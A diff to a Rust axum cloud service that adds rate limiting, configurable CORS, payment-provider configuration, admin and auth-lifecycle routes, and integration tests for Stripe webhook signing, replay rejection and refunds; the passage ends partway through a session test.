@@ -1,12 +1,15 @@
 //! Lightweight commercial cloud control plane for `wpmmcc-dev` (`DOC-04` / `DOC-08`).
 
+pub mod admin;
 pub mod auth;
 pub mod billing;
 pub mod collab;
 pub mod db;
 pub mod payment_providers;
 pub mod pg_store;
+pub mod security;
 pub mod storage;
+pub mod template_scan;
 pub mod templates;
 
 use std::fs;
@@ -15,19 +18,25 @@ use std::sync::Arc;
 
 use axum::{
     Json, Router,
+    extract::DefaultBodyLimit,
     http::StatusCode,
+    middleware,
     response::{IntoResponse, Response},
-    routing::{get, post},
+    routing::{delete, get, post},
 };
 use base64::{Engine as _, engine::general_purpose::STANDARD as B64};
 use ring::hmac;
 use ring::rand::SystemRandom;
 use ring::signature::{Ed25519KeyPair, KeyPair};
 use thiserror::Error;
-use tower_http::cors::CorsLayer;
 
 use crate::db::CloudDb;
 use crate::pg_store::PgMirrorStore;
+use crate::security::{
+    CloudMetrics, SecurityMiddlewareState, SlidingWindowRateLimiter, build_cors_layer,
+    default_cors_origins_from_env, default_rate_limit_from_env, prometheus_metrics,
+    rate_limit_middleware,
+};
 use crate::storage::TemplateObjectStore;
 
 #[derive(Debug, Error)]
@@ -87,6 +96,42 @@ pub struct CloudState {
     pub internal_hmac_secret: String,
     pub cdn_hmac_secret: String,
     pub admin_secret: String,
+    pub admin_totp_secret: Option<String>,
+    pub cors_origins: Vec<String>,
+    pub rate_limit_per_min: u32,
+    pub stripe_secret_key: Option<String>,
+    pub stripe_api_base: String,
+    pub stripe_webhook_secret: Option<String>,
+    pub alipay_gateway_url: Option<String>,
+    pub alipay_app_id: String,
+    pub alipay_private_key_pem: Option<String>,
+    pub alipay_public_key_pem: Option<String>,
+    pub alipay_notify_url: Option<String>,
+    pub wechat_pay_api_base: Option<String>,
+    pub wechat_mch_id: String,
+    pub wechat_app_id: String,
+    pub wechat_serial_no: String,
+    pub wechat_api_v3_key: Option<String>,
+    pub wechat_private_key_pem: Option<String>,
+    pub wechat_platform_public_key_pem: Option<String>,
+    pub wechat_notify_url: Option<String>,
+    pub mail_api_url: Option<String>,
+    pub mail_api_key: Option<String>,
+    pub mail_from: String,
+    pub expose_dev_tokens: bool,
+    pub metrics: Arc<CloudMetrics>,
+}
+
+fn env_first_nonempty(keys: &[&str]) -> Option<String> {
+    for key in keys {
+        if let Ok(v) = std::env::var(key) {
+            let trimmed = v.trim();
+            if !trimmed.is_empty() {
+                return Some(trimmed.to_string());
+            }
+        }
+    }
+    None
 }
 
 impl CloudState {
@@ -121,6 +166,46 @@ impl CloudState {
     ) -> Result<Self, CloudError> {
         fs::create_dir_all(&storage_dir)?;
         let kp = load_or_create_relay_signing_key(&storage_dir)?;
+        let admin_totp_secret = env_first_nonempty(&["WPMMCC_ADMIN_TOTP_SECRET"]);
+        let stripe_secret_key =
+            env_first_nonempty(&["WPMMCC_STRIPE_SECRET_KEY", "STRIPE_SECRET_KEY"]);
+        let stripe_api_base =
+            env_first_nonempty(&["WPMMCC_STRIPE_API_BASE", "STRIPE_API_BASE"])
+                .unwrap_or_else(|| "https://api.stripe.com".to_string());
+        let stripe_webhook_secret =
+            env_first_nonempty(&["WPMMCC_STRIPE_WEBHOOK_SECRET", "STRIPE_WEBHOOK_SECRET"]);
+        let alipay_gateway_url =
+            env_first_nonempty(&["WPMMCC_ALIPAY_GATEWAY_URL", "ALIPAY_GATEWAY_URL"]);
+        let alipay_app_id = env_first_nonempty(&["WPMMCC_ALIPAY_APP_ID", "ALIPAY_APP_ID"])
+            .unwrap_or_else(|| "2026000100000001".to_string());
+        let alipay_private_key_pem = env_first_nonempty(&["WPMMCC_ALIPAY_PRIVATE_KEY_PEM"]);
+        let alipay_public_key_pem = env_first_nonempty(&["WPMMCC_ALIPAY_PUBLIC_KEY_PEM"]);
+        let alipay_notify_url = env_first_nonempty(&["WPMMCC_ALIPAY_NOTIFY_URL"]);
+        let wechat_pay_api_base =
+            env_first_nonempty(&["WPMMCC_WECHAT_API_BASE", "WECHAT_PAY_API_BASE"]);
+        let wechat_mch_id = env_first_nonempty(&["WPMMCC_WECHAT_MCH_ID", "WECHAT_MCH_ID"])
+            .unwrap_or_else(|| "1900000109".to_string());
+        let wechat_app_id = env_first_nonempty(&["WPMMCC_WECHAT_APP_ID", "WECHAT_APP_ID"])
+            .unwrap_or_else(|| "wx8888888888888888".to_string());
+        let wechat_serial_no = env_first_nonempty(&["WPMMCC_WECHAT_SERIAL_NO"])
+            .unwrap_or_else(|| "SERIAL_DEV_0001".to_string());
+        let wechat_api_v3_key = env_first_nonempty(&["WPMMCC_WECHAT_API_V3_KEY"]);
+        let wechat_private_key_pem = env_first_nonempty(&["WPMMCC_WECHAT_PRIVATE_KEY_PEM"]);
+        let wechat_platform_public_key_pem =
+            env_first_nonempty(&["WPMMCC_WECHAT_PLATFORM_PUBLIC_KEY_PEM"]);
+        let wechat_notify_url = env_first_nonempty(&["WPMMCC_WECHAT_NOTIFY_URL"]);
+        let mail_api_url = env_first_nonempty(&["WPMMCC_MAIL_API_URL"]);
+        let mail_api_key = env_first_nonempty(&["WPMMCC_MAIL_API_KEY"]);
+        let mail_from = env_first_nonempty(&["WPMMCC_MAIL_FROM"])
+            .unwrap_or_else(|| "noreply@wpmmcc.dev".to_string());
+        let smtp_configured = std::env::var("WPMMCC_SMTP_HOST")
+            .ok()
+            .is_some_and(|s| !s.trim().is_empty());
+        let expose_dev_tokens = std::env::var("WPMMCC_EXPOSE_DEV_TOKENS")
+            .ok()
+            .map(|s| s.trim() == "1")
+            .unwrap_or(!smtp_configured && mail_api_url.is_none());
+
         Ok(Self {
             db,
             pg_store: None,
@@ -131,6 +216,30 @@ impl CloudState {
             internal_hmac_secret,
             cdn_hmac_secret,
             admin_secret,
+            admin_totp_secret,
+            cors_origins: default_cors_origins_from_env(),
+            rate_limit_per_min: default_rate_limit_from_env(),
+            stripe_secret_key,
+            stripe_api_base,
+            stripe_webhook_secret,
+            alipay_gateway_url,
+            alipay_app_id,
+            alipay_private_key_pem,
+            alipay_public_key_pem,
+            alipay_notify_url,
+            wechat_pay_api_base,
+            wechat_mch_id,
+            wechat_app_id,
+            wechat_serial_no,
+            wechat_api_v3_key,
+            wechat_private_key_pem,
+            wechat_platform_public_key_pem,
+            wechat_notify_url,
+            mail_api_url,
+            mail_api_key,
+            mail_from,
+            expose_dev_tokens,
+            metrics: Arc::new(CloudMetrics::default()),
         })
     }
 
@@ -139,31 +248,238 @@ impl CloudState {
         self
     }
 
+    pub fn with_admin_totp_secret(mut self, secret: Option<String>) -> Self {
+        self.admin_totp_secret = secret.map(|s| s.trim().to_string()).filter(|s| !s.is_empty());
+        self
+    }
+
+    pub fn with_cors_origins(mut self, origins: Vec<String>) -> Self {
+        self.cors_origins = origins;
+        self
+    }
+
+    pub fn with_rate_limit_per_min(mut self, limit_per_min: u32) -> Self {
+        self.rate_limit_per_min = limit_per_min;
+        self
+    }
+
+    pub fn with_stripe_config(
+        mut self,
+        secret_key: Option<String>,
+        api_base: Option<String>,
+    ) -> Self {
+        self.stripe_secret_key = secret_key
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(base) = api_base.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.stripe_api_base = base;
+        }
+        self
+    }
+
+    pub fn with_stripe_webhook_secret(mut self, secret: Option<String>) -> Self {
+        self.stripe_webhook_secret = secret
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self
+    }
+
+    pub fn with_alipay_config(
+        mut self,
+        gateway_url: Option<String>,
+        app_id: Option<String>,
+    ) -> Self {
+        self.alipay_gateway_url = gateway_url
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(id) = app_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.alipay_app_id = id;
+        }
+        self
+    }
+
+    pub fn with_alipay_rsa2_config(
+        mut self,
+        gateway_url: Option<String>,
+        app_id: Option<String>,
+        private_key_pem: Option<String>,
+        public_key_pem: Option<String>,
+        notify_url: Option<String>,
+    ) -> Self {
+        self.alipay_gateway_url = gateway_url
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(id) = app_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.alipay_app_id = id;
+        }
+        self.alipay_private_key_pem = private_key_pem
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.alipay_public_key_pem = public_key_pem
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.alipay_notify_url = notify_url
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self
+    }
+
+    pub fn with_wechat_pay_config(
+        mut self,
+        api_base: Option<String>,
+        mch_id: Option<String>,
+        app_id: Option<String>,
+    ) -> Self {
+        self.wechat_pay_api_base = api_base
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(mch) = mch_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.wechat_mch_id = mch;
+        }
+        if let Some(app) = app_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.wechat_app_id = app;
+        }
+        self
+    }
+
+    #[allow(clippy::too_many_arguments)]
+    pub fn with_wechat_pay_v3_config(
+        mut self,
+        api_base: Option<String>,
+        mch_id: Option<String>,
+        app_id: Option<String>,
+        serial_no: Option<String>,
+        api_v3_key: Option<String>,
+        private_key_pem: Option<String>,
+        platform_public_key_pem: Option<String>,
+        notify_url: Option<String>,
+    ) -> Self {
+        self.wechat_pay_api_base = api_base
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(mch) = mch_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.wechat_mch_id = mch;
+        }
+        if let Some(app) = app_id.map(|s| s.trim().to_string()).filter(|s| !s.is_empty()) {
+            self.wechat_app_id = app;
+        }
+        if let Some(sn) = serial_no
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty())
+        {
+            self.wechat_serial_no = sn;
+        }
+        self.wechat_api_v3_key = api_v3_key
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.wechat_private_key_pem = private_key_pem
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.wechat_platform_public_key_pem = platform_public_key_pem
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.wechat_notify_url = notify_url
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self
+    }
+
+    pub fn with_mail_api_config(
+        mut self,
+        api_url: Option<String>,
+        api_key: Option<String>,
+        mail_from: Option<String>,
+    ) -> Self {
+        self.mail_api_url = api_url
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        self.mail_api_key = api_key
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty());
+        if let Some(from) = mail_from
+            .map(|s| s.trim().to_string())
+            .filter(|s| !s.is_empty())
+        {
+            self.mail_from = from;
+        }
+        self
+    }
+
+    pub fn with_expose_dev_tokens(mut self, expose: bool) -> Self {
+        self.expose_dev_tokens = expose;
+        self
+    }
+
+    pub fn should_expose_dev_tokens(&self) -> bool {
+        self.expose_dev_tokens
+    }
+
     pub fn relay_public_key_b64(&self) -> String {
         B64.encode(self.relay_signing_key.public_key().as_ref())
     }
 }
 
 pub fn build_router(state: CloudState) -> Router {
+    let sec_state = SecurityMiddlewareState {
+        limiter: Arc::new(SlidingWindowRateLimiter::new(state.rate_limit_per_min)),
+        metrics: state.metrics.clone(),
+    };
+    let cors_layer = build_cors_layer(&state.cors_origins);
+    let large_upload_limit = DefaultBodyLimit::max(36 * 1024 * 1024);
+
     Router::new()
         .route("/health", get(health))
+        .route("/metrics", get(prometheus_metrics))
         .route("/v1/meta/relay-public-key", get(relay_public_key))
-        // Auth & Quotas
+        // Auth Lifecycle & Quotas
         .route("/v1/auth/register", post(auth::register))
         .route("/v1/auth/login", post(auth::login))
+        .route(
+            "/v1/auth/request-email-verify",
+            post(auth::request_email_verify),
+        )
+        .route("/v1/auth/verify-email", post(auth::verify_email))
+        .route(
+            "/v1/auth/password-reset/request",
+            post(auth::password_reset_request),
+        )
+        .route(
+            "/v1/auth/password-reset/confirm",
+            post(auth::password_reset_confirm),
+        )
+        .route("/v1/auth/sessions", get(auth::list_sessions))
+        .route(
+            "/v1/auth/sessions/{device_id}",
+            delete(auth::revoke_session),
+        )
         .route("/v1/me", get(auth::me))
-        // Commercial Billing & Relay Metering
+        // Commercial Billing, Receipts & Relay Metering
         .route("/v1/billing/checkout", post(billing::checkout))
+        .route("/v1/billing/orders", get(billing::list_orders))
+        .route(
+            "/v1/billing/orders/{id}/receipt",
+            get(billing::get_order_receipt),
+        )
         .route("/v1/billing/webhook", post(billing::billing_webhook))
         .route(
             "/v1/billing/webhook/{provider}",
             post(payment_providers::provider_webhook),
         )
         .route("/v1/internal/relay/usage", post(billing::ingest_relay_usage))
-        // Template Marketplace & 10,000+ ACL
+        // Template Marketplace, Security Scan, Binary Upload & 10,000+ ACL
         .route(
             "/v1/templates",
-            get(templates::list_templates).post(templates::publish_template),
+            get(templates::list_templates)
+                .post(templates::publish_template)
+                .layer(large_upload_limit),
+        )
+        .route(
+            "/v1/templates/upload",
+            post(templates::upload_template).layer(large_upload_limit),
+        )
+        .route(
+            "/v1/templates/{id}/versions",
+            post(templates::publish_template_version).layer(large_upload_limit),
         )
         .route("/v1/templates/redeem", post(templates::redeem_invite_code))
         .route("/v1/templates/{id}/grants/csv", post(templates::grant_csv))
@@ -180,16 +496,59 @@ pub fn build_router(state: CloudState) -> Router {
             "/v1/cdn/templates/{id}/{version}",
             get(templates::cdn_download),
         )
+        // Admin RBAC/TOTP Console & Audit Logs
         .route(
             "/v1/admin/templates/{id}/suspend",
             post(templates::admin_suspend_template),
         )
+        .route(
+            "/v1/admin/templates/{id}/unsuspend",
+            post(admin::unsuspend_template),
+        )
+        .route("/v1/admin/overview", get(admin::overview))
+        .route(
+            "/v1/admin/templates",
+            get(admin::list_templates)
+                .post(templates::admin_publish_official_template)
+                .layer(large_upload_limit),
+        )
+        .route(
+            "/v1/admin/templates/upload",
+            post(templates::admin_upload_official_template).layer(large_upload_limit),
+        )
+        .route(
+            "/v1/admin/templates/{id}/versions",
+            post(templates::admin_publish_official_version).layer(large_upload_limit),
+        )
+        .route(
+            "/v1/admin/templates/{id}/review",
+            post(admin::review_template),
+        )
+        .route("/v1/admin/users", get(admin::list_users))
+        .route(
+            "/v1/admin/users/{id}/status",
+            post(admin::update_user_status),
+        )
+        .route(
+            "/v1/admin/users/{id}/membership-grant",
+            post(admin::grant_membership),
+        )
+        .route("/v1/admin/orders", get(admin::list_orders))
+        .route("/v1/admin/orders/{id}/refund", post(admin::refund_order))
+        .route("/v1/admin/audit-logs", get(admin::list_audit_logs))
         // Shared Projects (100 x 5), Rendezvous & Relay Tickets
         .route(
             "/v1/shared-projects",
             get(collab::list_shared_projects).post(collab::create_shared_project),
         )
-        .route("/v1/shared-projects/{id}/members", post(collab::add_member))
+        .route(
+            "/v1/shared-projects/{id}/members",
+            get(collab::list_members).post(collab::add_member),
+        )
+        .route(
+            "/v1/shared-projects/{id}/members/{user_id}",
+            delete(collab::remove_member),
+        )
         .route(
             "/v1/shared-projects/{id}/rendezvous",
             post(collab::rendezvous),
@@ -198,7 +557,11 @@ pub fn build_router(state: CloudState) -> Router {
             "/v1/shared-projects/{id}/relay-ticket",
             post(collab::issue_relay_ticket),
         )
-        .layer(CorsLayer::permissive())
+        .layer(middleware::from_fn_with_state(
+            sec_state,
+            rate_limit_middleware,
+        ))
+        .layer(cors_layer)
         .with_state(state)
 }
 
@@ -738,7 +1101,7 @@ mod tests {
         let captured: CapturedPut = Arc::new(Mutex::new(None));
         let cap_ref = captured.clone();
         let mock_s3 = Router::new().route(
-            "/wpmmcc-tpls/templates/{name}",
+            "/wpmmcc-tpls/templates/{tpl_id}/{file}",
             put(move |headers: axum::http::HeaderMap, body: Bytes| {
                 let target = cap_ref.clone();
                 async move {
@@ -821,7 +1184,13 @@ mod tests {
             .await
             .unwrap();
         let presigned = acq["download_url"].as_str().unwrap();
-        assert!(presigned.starts_with("https://cdn.wpmmcc.dev/wpmmcc-tpls/templates/"));
+        assert!(
+            presigned.starts_with(&format!(
+                "https://cdn.wpmmcc.dev/wpmmcc-tpls/templates/{tpl_id}/ver_"
+            )),
+            "unexpected presigned URL: {presigned}"
+        );
+        assert!(presigned.contains(".tplpkg?"));
         assert!(presigned.contains("X-Amz-Algorithm=AWS4-HMAC-SHA256"));
         assert!(presigned.contains("X-Amz-Signature="));
 
@@ -829,8 +1198,15 @@ mod tests {
         srv.abort();
     }
 
+    fn stripe_sign_header(secret: &str, ts: i64, body: &[u8]) -> String {
+        let mut signed = format!("{ts}.").into_bytes();
+        signed.extend_from_slice(body);
+        let sig = storage::hmac_sha256_hex(secret.as_bytes(), &signed);
+        format!("t={ts},v1={sig}")
+    }
+
     #[tokio::test]
-    async fn payment_provider_webhooks_handle_stripe_alipay_wechat_replay_and_refund() {
+    async fn payment_provider_webhooks_handle_stripe_nested_events_replay_unpaid_and_refund() {
         let (_dir, _state, base, handle) = spawn_cloud("pay-providers").await;
         let client = reqwest::Client::builder().no_proxy().build().unwrap();
 
@@ -846,38 +1222,94 @@ mod tests {
             .json()
             .await
             .unwrap();
-        let order_id = chk["order_id"].as_str().unwrap();
+        let order_id = chk["order_id"].as_str().unwrap().to_string();
 
-        // 1. Replay-expired Stripe webhook MUST be rejected 401
-        let body = serde_json::to_vec(&serde_json::json!({
+        // 1. Legacy flat payload MUST be rejected 400 Bad Request even with valid signature!
+        let now_ts = Utc::now().timestamp();
+        let flat_body = serde_json::to_vec(&serde_json::json!({
             "event_type": "checkout.session.completed",
             "order_id": order_id
         }))
         .unwrap();
-        let old_ts = Utc::now().timestamp() - 900;
-        let mut old_signed = format!("{old_ts}.").into_bytes();
-        old_signed.extend_from_slice(&body);
-        let old_sig = storage::hmac_sha256_hex(b"bill_sec", &old_signed);
+        let flat_resp = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &flat_body))
+            .header("Content-Type", "application/json")
+            .body(flat_body)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(flat_resp.status(), StatusCode::BAD_REQUEST);
+
+        // 2. Replay-expired Stripe webhook MUST be rejected 401
+        let paid_event_body = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_test_paid_1",
+            "type": "checkout.session.completed",
+            "data": {
+                "object": {
+                    "id": "cs_test_001",
+                    "payment_status": "paid",
+                    "payment_intent": "pi_test_001",
+                    "metadata": { "order_id": order_id }
+                }
+            }
+        }))
+        .unwrap();
+        let old_ts = now_ts - 900;
         let bad = client
             .post(format!("{base}/v1/billing/webhook/stripe"))
-            .header("Stripe-Signature", format!("t={old_ts},v1={old_sig}"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", old_ts, &paid_event_body))
             .header("Content-Type", "application/json")
-            .body(body.clone())
+            .body(paid_event_body.clone())
             .send()
             .await
             .unwrap();
         assert_eq!(bad.status(), StatusCode::UNAUTHORIZED);
 
-        // 2. Fresh Stripe webhook MUST activate $15/yr membership
-        let now_ts = Utc::now().timestamp();
-        let mut signed = format!("{now_ts}.").into_bytes();
-        signed.extend_from_slice(&body);
-        let good_sig = storage::hmac_sha256_hex(b"bill_sec", &signed);
+        // 3. Nested checkout.session.completed with payment_status="unpaid" MUST return 200 WITHOUT activating!
+        let unpaid_body = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_test_unpaid_1",
+            "type": "checkout.session.completed",
+            "data": {
+                "object": {
+                    "id": "cs_test_unpaid",
+                    "payment_status": "unpaid",
+                    "payment_intent": "pi_test_unpaid",
+                    "metadata": { "order_id": order_id }
+                }
+            }
+        }))
+        .unwrap();
+        let unpaid_resp = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &unpaid_body))
+            .header("Content-Type", "application/json")
+            .body(unpaid_body)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(unpaid_resp.status(), StatusCode::OK);
+        let unpaid_json: serde_json::Value = unpaid_resp.json().await.unwrap();
+        assert_eq!(unpaid_json["action"], "ignored_unpaid");
+        assert_eq!(unpaid_json["activated"], false);
+
+        let me0: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me0["is_paid_member"], false);
+
+        // 4. Fresh nested Stripe checkout.session.completed (payment_status="paid") activates membership & persists provider_trade_no
         let ok = client
             .post(format!("{base}/v1/billing/webhook/stripe"))
-            .header("Stripe-Signature", format!("t={now_ts},v1={good_sig}"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &paid_event_body))
             .header("Content-Type", "application/json")
-            .body(body)
+            .body(paid_event_body)
             .send()
             .await
             .unwrap();
@@ -894,18 +1326,79 @@ mod tests {
             .unwrap();
         assert_eq!(me1["is_paid_member"], true);
 
-        // 3. Stripe charge.refunded revokes membership cleanly
-        let ref_body = serde_json::to_vec(&serde_json::json!({
-            "event_type": "charge.refunded",
-            "order_id": order_id
+        let rcpt: serde_json::Value = client
+            .get(format!("{base}/v1/billing/orders/{order_id}/receipt"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(rcpt["provider_trade_no"], "pi_test_001");
+
+        // 5. Async payment succeeded using client_reference_id fallback activates top-up order
+        let chk_top: serde_json::Value = client
+            .post(format!("{base}/v1/billing/checkout"))
+            .bearer_auth(&tok)
+            .json(&serde_json::json!({ "sku": "relay_topup_1tb_3usd" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let top_order_id = chk_top["order_id"].as_str().unwrap().to_string();
+        let async_body = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_test_async_1",
+            "type": "checkout.session.async_payment_succeeded",
+            "data": {
+                "object": {
+                    "id": "cs_test_async_002",
+                    "client_reference_id": top_order_id,
+                    "payment_intent": "pi_test_async_002"
+                }
+            }
         }))
         .unwrap();
-        let mut ref_signed = format!("{now_ts}.").into_bytes();
-        ref_signed.extend_from_slice(&ref_body);
-        let ref_sig = storage::hmac_sha256_hex(b"bill_sec", &ref_signed);
+        let async_resp = client
+            .post(format!("{base}/v1/billing/webhook/stripe"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &async_body))
+            .header("Content-Type", "application/json")
+            .body(async_body)
+            .send()
+            .await
+            .unwrap();
+        assert!(async_resp.status().is_success());
+
+        let me_top: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me_top["relay_topup_bytes"], db::ONE_TB_BYTES);
+
+        // 6. Nested Stripe charge.refunded matched via payment_intent revokes ONLY the membership order (preserving top-up!)
+        let ref_body = serde_json::to_vec(&serde_json::json!({
+            "id": "evt_test_refund_1",
+            "type": "charge.refunded",
+            "data": {
+                "object": {
+                    "id": "ch_test_001",
+                    "payment_intent": "pi_test_001",
+                    "refunded": true,
+                    "refunds": { "data": [{ "id": "re_test_001" }] }
+                }
+            }
+        }))
+        .unwrap();
         let ref_resp = client
             .post(format!("{base}/v1/billing/webhook/stripe"))
-            .header("Stripe-Signature", format!("t={now_ts},v1={ref_sig}"))
+            .header("Stripe-Signature", stripe_sign_header("bill_sec", now_ts, &ref_body))
             .header("Content-Type", "application/json")
             .body(ref_body)
             .send()
@@ -923,6 +1416,7 @@ mod tests {
             .await
             .unwrap();
         assert_eq!(me2["is_paid_member"], false);
+        assert_eq!(me2["relay_topup_bytes"], db::ONE_TB_BYTES);
 
         handle.abort();
     }
@@ -954,6 +1448,4849 @@ mod tests {
         assert_eq!(resp["storage_backend"], "sqlite");
         assert_eq!(resp["object_store"], "local");
         assert_eq!(resp["free_tier_requires_login"], false);
+        handle.abort();
+    }
+
+    async fn spawn_cloud_with_state(
+        state: CloudState,
+    ) -> (String, tokio::task::JoinHandle<()>) {
+        let listener = TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let addr = listener.local_addr().unwrap();
+        let h = tokio::spawn(async move {
+            let _ = axum::serve(listener, build_router(state)).await;
+        });
+        (format!("http://{addr}"), h)
+    }
+
+    fn make_test_tar_zst(entries: Vec<(&str, tar::EntryType, &[u8])>) -> Vec<u8> {
+        let mut tar_buf = Vec::new();
+        {
+            let mut builder = tar::Builder::new(&mut tar_buf);
+            for (path, etype, data) in entries {
+                let mut header = tar::Header::new_gnu();
+                header.set_entry_type(etype);
+                header.set_size(data.len() as u64);
+                header.set_mode(0o644);
+                header.set_path(path).unwrap_or_else(|_| {
+                    let bytes = path.as_bytes();
+                    let mut name_field = [0u8; 100];
+                    let n = bytes.len().min(100);
+                    name_field[..n].copy_from_slice(&bytes[..n]);
+                    header.as_gnu_mut().unwrap().name = name_field;
+                });
+                header.set_cksum();
+                builder.append(&header, data).unwrap();
+            }
+            builder.finish().unwrap();
+        }
+        zstd::stream::encode_all(std::io::Cursor::new(&tar_buf), 3).unwrap()
+    }
+
+    fn make_spec_tplpkg(profile: &str, extra_files: Vec<(&str, &[u8])>) -> Vec<u8> {
+        let tpl_json = serde_json::json!({
+            "schema_version": "1.0",
+            "template_id": "test-tpl",
+            "name": "Test Template",
+            "version": "1.0.0",
+            "profile": profile
+        })
+        .to_string();
+        let mut entries: Vec<(&str, tar::EntryType, &[u8])> = vec![
+            ("template.json", tar::EntryType::Regular, tpl_json.as_bytes()),
+            ("wizard.schema.json", tar::EntryType::Regular, b"{}"),
+            ("scaffold/wpmmcc.json", tar::EntryType::Regular, b"{}"),
+            ("scaffold/workspace.toml", tar::EntryType::Regular, b"[workspace]"),
+            ("scaffold/AGENTS.md", tar::EntryType::Regular, b"# AGENTS"),
+            (
+                "scaffold/standards/constitution.md",
+                tar::EntryType::Regular,
+                b"# Constitution",
+            ),
+        ];
+        for (p, content) in extra_files {
+            entries.push((p, tar::EntryType::Regular, content));
+        }
+        make_test_tar_zst(entries)
+    }
+
+    #[tokio::test]
+    async fn auth_lifecycle_email_verify_password_reset_sessions_and_ban_enforcement() {
+        let (_dir, _state, base, handle) = spawn_cloud("auth-lifecycle").await;
+        let client = reqwest::Client::builder().no_proxy().build().unwrap();
+
+        let (uid, tok1) = register_and_pay(&client, &base, "life@auth.test", false).await;
+
+        let me0: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me0["email_verified"], false);
+        assert_eq!(me0["status"], "active");
+
+        // Request and confirm email verification
+        let req_ver: serde_json::Value = client
+            .post(format!("{base}/v1/auth/request-email-verify"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let verify_token = req_ver["verify_token"].as_str().unwrap();
+
+        let ver_resp: serde_json::Value = client
+            .post(format!("{base}/v1/auth/verify-email"))
+            .json(&serde_json::json!({ "token": verify_token }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(ver_resp["email_verified"], true);
+
+        let me1: serde_json::Value = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        assert_eq!(me1["email_verified"], true);
+
+        // Password reset flow invalidates old password and old sessions
+        let reset_req: serde_json::Value = client
+            .post(format!("{base}/v1/auth/password-reset/request"))
+            .json(&serde_json::json!({ "email": "life@auth.test" }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let reset_tok = reset_req["reset_token"].as_str().unwrap();
+
+        let reset_conf = client
+            .post(format!("{base}/v1/auth/password-reset/confirm"))
+            .json(&serde_json::json!({
+                "token": reset_tok,
+                "new_password": "new_strong_password"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert!(reset_conf.status().is_success());
+
+        // Old token revoked on password reset
+        let old_me = client
+            .get(format!("{base}/v1/me"))
+            .bearer_auth(&tok1)
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(old_me.status(), StatusCode::UNAUTHORIZED);
+
+        // Old password fails, new password succeeds on two devices
+        let bad_login = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "life@auth.test",
+                "password": "password123",
+                "device_id": "laptop-1"
+            }))
+            .send()
+            .await
+            .unwrap();
+        assert_eq!(bad_login.status(), StatusCode::UNAUTHORIZED);
+
+        let login1: serde_json::Value = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "life@auth.test",
+                "password": "new_strong_password",
+                "device_id": "laptop-1"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let tok_dev1 = login1["access_token"].as_str().unwrap().to_string();
+
+        let login2: serde_json::Value = client
+            .post(format!("{base}/v1/auth/login"))
+            .json(&serde_json::json!({
+                "email": "life@auth.test",
+                "password": "new_strong_password",
+                "device_id": "desktop-2"
+            }))
+            .send()
+            .await
+            .unwrap()
+            .json()
+            .await
+            .unwrap();
+        let tok_dev2 = login2["access_token"].as_str().unwrap().to_string();
+
+        let sessions: serde_json::Value = client
+            .get(format!("{base}/v1/auth/sessions"))
+            .bearer_auth(&tok_dev1)
